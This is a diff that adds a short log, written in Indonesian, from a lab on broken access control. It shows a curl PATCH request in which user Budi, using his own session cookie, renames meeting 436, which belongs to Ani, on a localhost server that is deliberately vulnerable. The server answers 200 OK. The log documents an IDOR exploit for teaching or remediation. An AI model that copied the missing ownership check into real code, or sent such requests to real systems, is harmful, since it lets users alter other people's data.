@@ -1,0 +1,19 @@
+# A01 SEBELUM (kode LAB rentan: where { id } tanpa ownerId) — 2026-12-19T17:13:45+07:00
+$ curl -i -b .lab/budi.txt -X PATCH -d {"title":"Diubah oleh Budi"} http://localhost:3000/api/v1/meetings/436/   # meeting 436 milik Ani
+HTTP/1.1 200 OK
+Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; style-src 'self' 'unsafe-inline'; img-src 'self' blob: data:; font-src 'self'; connect-src 'self'; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'
+X-Frame-Options: DENY
+X-Content-Type-Options: nosniff
+Referrer-Policy: same-origin
+Permissions-Policy: camera=(), microphone=(), geolocation=(), display-capture=(), browsing-topics=()
+Cross-Origin-Opener-Policy: same-origin
+vary: rsc, next-router-state-tree, next-router-prefetch, next-router-segment-prefetch
+cache-control: no-store
+content-type: application/json
+Date: Sat, 19 Dec 2026 10:13:48 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+{"id":436,"sessionCode":"LAB-XSS","title":"Diubah oleh Budi","createdAt":"2026-12-19T10:08:46.981Z","segmentCount":0}
+
